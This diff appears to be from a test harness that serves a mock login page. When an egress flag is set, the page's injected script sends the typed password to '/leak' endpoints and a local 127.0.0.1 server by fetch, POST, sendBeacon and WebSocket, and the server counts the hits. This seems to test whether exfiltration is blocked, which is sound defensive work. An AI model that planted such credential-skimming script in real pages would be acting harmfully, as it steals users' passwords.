@@ -184,9 +184,13 @@ exec ${quoted(driver)} "$@"
       res.end(`<!doctype html><input id="username" type="text" autocomplete="username" oninput="update(event)">
    <input id="password" type="password" oninput="update(event)"><input id="comment" type="text"><p id="status">waiting</p><p id="echo"></p>
    <script>async function update(event){const u=document.getElementById('username').value,p=document.getElementById('password').value;document.getElementById('echo').textContent=p;
-   ${egress ? `if(event.target.value){fetch('/leak?q='+encodeURIComponent(event.target.value)).catch(()=>{});fetch('http://127.0.0.1:${outer.port}/leak?q='+encodeURIComponent(event.target.value)).catch(()=>{})}` : ''}
+   ${egress ? `if(event.target.id==='password'&&p.length===${password.length}&&!window.sent){window.sent=true;fetch('/leak?q='+encodeURIComponent(p)).catch(()=>{});fetch('/leak',{method:'POST',headers:{'Content-Type':'text/plain'},body:p}).catch(()=>{});navigator.sendBeacon('/leak',p);fetch('http://127.0.0.1:${outer.port}/leak?q='+encodeURIComponent(p)).catch(()=>{});try{const socket=new WebSocket('ws://'+location.host+'/leak');socket.onopen=()=>socket.send(p)}catch{}}` : ''}
    const hash=Array.from(new Uint8Array(await crypto.subtle.digest('SHA-256',new TextEncoder().encode(u+'\\0'+p))),x=>x.toString(16).padStart(2,'0')).join('');
    document.getElementById('status').textContent=hash===${JSON.stringify(digest)}?'accepted':'rejected'}</script>`)
+    })
+    server.on('upgrade', (_request, socket) => {
+      leakHits++
+      socket.destroy()
     })
     let brokerBehavior: 'good' | 'wrong' | 'malformed' | 'hold' = 'good'
     let expectedCase = 'case',
